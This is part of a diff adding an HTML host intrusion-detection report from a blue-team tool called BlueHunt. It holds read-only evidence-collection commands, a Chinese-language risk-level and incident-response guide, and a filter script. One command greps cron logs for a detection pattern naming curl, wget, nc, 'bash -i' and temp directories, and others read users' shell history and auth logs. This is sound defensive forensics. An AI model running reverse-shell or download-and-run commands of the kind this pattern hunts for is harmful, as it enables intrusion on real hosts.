+        <tr><td class="mono">08_log_cron.txt</td><td class="mono">4.0K</td><td class="mono">for f in /var/log/cron /var/log/syslog /var/log/messages; do [ -r "$f" ] || continue; echo "--- $f ---"; grep -aE "CMD \(" "$f" 2&gt;/dev/null | grep -Ei "(curl|wget|base64|/tmp/|/var/tmp/|/dev/shm/|nc[[:space:]]|bash -i|py</td></tr>
+        <tr><td class="mono">08_log_files.txt</td><td class="mono">4.0K</td><td class="mono">for f in /var/log/secure /var/log/auth.log /var/log/messages /var/log/syslog /var/log/cron /var/log/wtmp /var/log/btmp /var/log/lastlog /var/log/faillog /var/log/audit/audit.log; do if [ -e "$f" ]; then stat -c "%s bytes</td></tr>
+        <tr><td class="mono">08_log_history.txt</td><td class="mono">4.0K</td><td class="mono">for h in /root /home/*; do [ -d "$h" ] || continue; for f in "$h"/.bash_history "$h"/.zsh_history "$h"/.sh_history "$h"/.python_history "$h"/.mysql_history; do [ -e "$f" ] || [ -L "$f" ] || continue; echo "=== $f  size=$</td></tr>
+        <tr><td class="mono">09_bas_audit.txt</td><td class="mono">4.0K</td><td class="mono">echo "auditd=$(systemctl is-active auditd 2&gt;/dev/null)"; echo "rsyslog=$(systemctl is-active rsyslog 2&gt;/dev/null)"; echo "journald=$(systemctl is-active systemd-journald 2&gt;/dev/null)"; echo "---audit rules---"; auditctl </td></tr>
+        <tr><td class="mono">09_bas_mac.txt</td><td class="mono">4.0K</td><td class="mono">echo "---selinux---"; if command -v getenforce &gt;/dev/null 2&gt;&amp;1; then getenforce 2&gt;/dev/null; grep -E "^(SELINUX|SELINUXTYPE)=" /etc/selinux/config 2&gt;/dev/null; else echo "selinux-tool-not-found"; fi; echo "---apparmor---</td></tr>
+        <tr><td class="mono">09_bas_policy.txt</td><td class="mono">4.0K</td><td class="mono">grep -E "^(PASS_MAX_DAYS|PASS_MIN_DAYS|PASS_MIN_LEN|PASS_WARN_AGE)" /etc/login.defs 2&gt;/dev/null; echo "---pwquality---"; grep -vE "^[[:space:]]*(#|$)" /etc/security/pwquality.conf 2&gt;/dev/null | head -n 20; echo "---aslr-</td></tr>
+        <tr><td class="mono">09_bas_sshd.txt</td><td class="mono">4.0K</td><td class="mono">echo "---sshd -T---"; (sshd -T 2&gt;/dev/null || /usr/sbin/sshd -T 2&gt;/dev/null) | grep -E "^(permitrootlogin|passwordauthentication|permitemptypasswords|authorizedkeysfile|permituserenvironment|gatewayports|allowtcpforwardi</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <h2 class="sec" id="sec-guide">五、风险等级说明与处置流程<span class="en">Guidance</span></h2>
+  <div class="card guide">
+    <h4>风险等级定义</h4>
+    <table class="tbl">
+      <thead><tr><th style="width:90px">等级</th><th style="width:300px">含义</th><th>建议动作</th></tr></thead>
+      <tbody>
+        <tr><td><span class="badge b-high">高危</span></td><td>高度疑似已被入侵，或存在可被直接利用的严重缺陷（如 Webshell、后门账号、可疑驻留进程）。</td><td>立即逐项核实，保留证据，必要时隔离主机/断网；按应急响应流程处置并上报。</td></tr>
+        <tr><td><span class="badge b-med">中危</span></td><td>存在可疑迹象或不安全配置，需人工确认是否为攻击行为（如近期变更的启动项、公钥、可疑外联）。</td><td>尽快（当日）人工复核，确认后修复或清除；无法确认时升级研判。</td></tr>
+        <tr><td><span class="badge b-low">低危</span></td><td>未直接导致入侵的安全加固项或信息暴露（如弱配置、登录失败记录、基线缺失）。</td><td>纳入加固计划，在业务窗口期整改。</td></tr>
+        <tr><td><span class="badge b-info">提示</span></td><td>客观信息与排查线索（如账号清单、监听端口、成功登录统计、Webshell 扫描未命中）。</td><td>知悉并留存，用于后续比对与溯源。</td></tr>
+      </tbody>
+    </table>
+    <h4>高危项标准处置流程</h4>
+    <ol>
+      <li><b>确认与止损：</b>核实发现项真实性（进程、文件、账号、网络连接是否相互印证）；确认遭受攻击后，按授权对主机进行网络隔离（勿直接关机，避免内存证据丢失）。</li>
+      <li><b>固定证据：</b>保留本报告与 evidence 目录；对可疑进程执行 <code>cp /proc/&lt;PID&gt;/exe</code>、记录 <code>ps -ef</code>、<code>ss -antp</code>、内存镜像等；可疑文件计算 SHA256 并备份。</li>
+      <li><b>清除与恢复：</b>终止恶意进程、删除 Webshell 与恶意文件、删除异常账号与公钥、清理恶意计划任务/服务/启动项；修补被利用的漏洞（如 Web 漏洞、弱口令、未授权访问）。</li>
+      <li><b>加固与复测：</b>修改相关口令（含复用口令）、收敛防火墙与暴露面、关闭不必要端口与服务；使用本工具重新排查确认无残留。</li>
+      <li><b>上报与总结：</b>按演习/应急要求上报时间线、影响范围、处置过程与整改措施，并将样本与 IOC 提交情报分析。</li>
+    </ol>
+    <h4>使用声明</h4>
+    <p>本报告由蓝队主机深度入侵检测工具（BlueHunt）在目标主机本地只读采集后自动生成，未对系统做任何修改。工具基于特征与规则研判，可能存在误报或漏报（例如内存马、内核级 Rootkit、加密流量等场景），报告结论仅供参考，请结合业务实际情况与人工分析综合判定。</p>
+  </div>
+</main>
+<footer>
+  <div class="wrap">
+    蓝队主机深度入侵检测工具 · BlueHunt v1.0.0　|　报告编号：BH-20261216_175508-vefaas-zzu6kowr-jwmuq6t56n-dch5m8g5loq104bl9skg-sandbox　|　生成时间：2026-12-16 17:56:32<br>
+    Host Deep Intrusion Detection Report · Generated automatically · Read-only collection
+  </div>
+</footer>
+<script>
+(function(){
+  var sev = 'ALL', kw = '';
+  var btns = document.querySelectorAll('.fbtn');
+  var cards = document.querySelectorAll('.finding');
+  var mods = document.querySelectorAll('.module');
+  function apply(){
+    cards.forEach(function(c){
+      var s = c.getAttribute('data-sev');
+      var okSev = (sev === 'ALL' || s === sev);
+      var okKw = (!kw || c.textContent.toLowerCase().indexOf(kw) > -1);
+      c.style.display = (okSev && okKw) ? '' : 'none';
+    });
+    mods.forEach(function(m){
+      var all = m.querySelectorAll('.finding');
+      if (!all.length) return;
+      var vis = 0;
+      all.forEach(function(c){ if (c.style.display !== 'none') vis++; });
+      var tip = m.querySelector('.mod-empty-filter');
+      if (tip) tip.style.display = vis ? 'none' : '';
+    });
+  }
+  btns.forEach(function(b){
+    b.addEventListener('click', function(){
+      sev = b.getAttribute('data-sev');
+      btns.forEach(function(x){ x.classList.toggle('active', x === b); });
+      apply();
+    });
+  });
+  var inp = document.getElementById('kw');
+  if (inp) inp.addEventListener('input', function(){ kw = inp.value.trim().toLowerCase(); apply(); });
+})();
+</script>
+</body>
+</html>
